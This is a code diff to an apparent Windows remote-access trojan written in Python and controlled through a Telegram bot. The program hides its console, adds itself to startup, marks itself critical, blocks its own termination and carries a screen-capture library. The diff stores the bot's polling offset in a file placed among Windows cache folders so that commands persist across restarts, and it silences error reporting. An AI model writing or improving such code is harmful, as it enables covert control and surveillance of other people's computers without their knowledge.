@@ -17,7 +17,6 @@ import ctypes
 import platform
 import threading
 import subprocess
-import traceback
 import requests
 import numpy as np
 import mss
@@ -105,6 +104,29 @@ def get_computer_number():
     except Exception:
         _PC_NUMBER = 1000
         return 1000
+
+# ================= OFFSET =================
+
+def _offset_path():
+    return os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "offset.dat")
+
+def load_offset():
+    try:
+        p = _offset_path()
+        if os.path.exists(p):
+            with open(p, "r", encoding="utf-8") as f:
+                return int(f.read().strip())
+    except Exception:
+        pass
+    return None
+
+def save_offset(offset):
+    try:
+        os.makedirs(os.path.dirname(_offset_path()), exist_ok=True)
+        with open(_offset_path(), "w", encoding="utf-8") as f:
+            f.write(str(offset))
+    except Exception:
+        pass
 
 # ================= SINGLE INSTANCE =================
 
@@ -605,34 +627,43 @@ def get_updates(offset=None):
     if offset is not None:
         params["offset"] = offset
     try:
-        r = requests.get(f"{API}/getUpdates", params=params, timeout=35)
+        r = requests.get(f"{API}/getUpdates", params=params, timeout=50)
         if r.status_code == 200:
             return r.json().get("result", [])
+        if r.status_code == 409:
+            now = time.time()
+            if now - _last_err_ts > 300:
+                _last_err_ts = now
+                diag("⚠️ 409 Conflict (вебхук/дубль)")
         return None
-    except Exception:
+    except requests.exceptions.Timeout:
+        return []
+    except Exception as e:
+        now = time.time()
+        if now - _last_err_ts > 300:
+            _last_err_ts = now
+            diag(f"⚠️ getUpdates err: {e}")
         return None
 
 def poll_loop():
     global _last_err_ts
-    offset = None
+    offset = load_offset()
     while True:
         updates = get_updates(offset)
         if updates is None:
-            now = time.time()
-            if now - _last_err_ts > 30:
-                _last_err_ts = now
-                diag("⚠️ getUpdates вернул None (сеть/токен/вебхук?)")
-        else:
-            for upd in updates:
-                offset = upd["update_id"] + 1
-                msg = upd.get("message") or upd.get("channel_post") or {}
-                text = msg.get("text", "")
-                user = msg.get("from", {}).get("id")
-                if ALLOWED_USER and user != ALLOWED_USER:
-                    continue
-                if text:
-                    diag(f"📩 cmd: {text[:50]}")
-                    handle_command(text)
+            time.sleep(3)
+            continue
+        for upd in updates:
+            offset = upd["update_id"] + 1
+            save_offset(offset)
+            msg = upd.get("message") or upd.get("channel_post") or {}
+            text = msg.get("text", "")
+            user = msg.get("from", {}).get("id")
+            if ALLOWED_USER and user != ALLOWED_USER:
+                continue
+            if text:
+                diag(f"📩 cmd: {text[:50]}")
+                handle_command(text)
         time.sleep(1)
 
 # ================= АВТОЗАПУСК / SYSTEM =================
@@ -838,6 +869,13 @@ def cleanup_and_exit():
     except Exception:
         pass
 
+    try:
+        off_file = _offset_path()
+        if os.path.exists(off_file):
+            os.remove(off_file)
+    except Exception:
+        pass
+
     send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
     time.sleep(1)
     os._exit(0)
@@ -845,18 +883,14 @@ def cleanup_and_exit():
 # ================= MAIN =================
 
 def main():
-    # 1) диагностика до всего
     try:
         startup_checks()
-    except Exception as e:
-        diag(f"⚠️ startup_checks err: {e}")
+    except Exception:
+        pass
 
-    # 2) один экземпляр
     if is_already_running():
-        diag(f"⚠️ Второй экземпляр (pid={os.getpid()}) — выхожу")
         os._exit(0)
 
-    # 3) скрыть консоль
     try:
         ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
     except Exception:
@@ -864,18 +898,16 @@ def main():
 
     atexit.register(unset_critical)
 
-    # 4) автозагрузка
     try:
         add_to_startup()
-    except Exception as e:
-        diag(f"⚠️ add_to_startup err: {e}")
+    except Exception:
+        pass
 
-    # 5) защита / критичность
     try:
         critical = hide_and_protect()
         diag(f"critical={critical}")
-    except Exception as e:
-        diag(f"⚠️ hide_and_protect err: {e}")
+    except Exception:
+        pass
 
     threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
